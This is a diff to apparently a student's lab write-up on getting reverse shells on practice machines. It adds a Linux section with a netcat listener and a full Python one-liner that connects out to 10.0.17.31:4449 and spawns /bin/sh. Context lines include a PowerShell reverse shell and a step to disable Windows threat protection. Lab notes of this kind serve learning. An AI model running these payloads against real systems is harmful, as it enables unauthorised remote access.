@@ -107,6 +107,8 @@ nc -nlvp 4449
 
 <img width="818" height="323" alt="image" src="https://github.com/user-attachments/assets/08e60cf7-61bb-468e-b6c6-c550ec7f3157" />
 
+***
+
 * now for on pippin...
 
 * start a listening session on kali
@@ -125,6 +127,7 @@ nc -nlvp 4449
 
 <img width="715" height="677" alt="image" src="https://github.com/user-attachments/assets/9bb592fb-b99c-42e1-9e2a-f82e0e258e9d" />
 
+***
 
 * Windows Powershell Reverse Shell
 
@@ -138,7 +141,7 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient(â€˜10.0.17.31â€
 
 * turn off windows virus and threat protection
 
-<img width="863" height="625" alt="image" src="https://github.com/user-attachments/assets/9025d3a2-7903-402b-a1b3-595a0f056faf" />
+<img width="803" height="632" alt="image" src="https://github.com/user-attachments/assets/eeeadca4-4d3b-4137-b3ba-234ad57f825f" />
 
 * start a listening session on 4449 on kali
 
@@ -153,3 +156,37 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.31',44
 
 
 <img width="1065" height="566" alt="image" src="https://github.com/user-attachments/assets/95e3f779-50e0-48f7-916f-8d1c208ba437" />
+
+***
+
+* Reverse Shell Against a Linux Target
+
+* start a listening session on 4449 on kali
+
+```
+nc -nlvp 4449
+```
+
+* ssh into peregrin.took
+
+```
+ssh peregrin.took@10.0.5.21
+```
+
+* get to the correct place
+
+```
+cd /var/www/html
+```
+
+* run the connect command
+
+```
+python3 -c 'socket=__import__("socket");os=__import__("os");pty=__import__("pty");s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.31",4449));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'
+```
+
+<img width="1213" height="163" alt="image" src="https://github.com/user-attachments/assets/da326b35-c537-4fd7-a6a9-e116a5c6edee" />
+
+
+
+
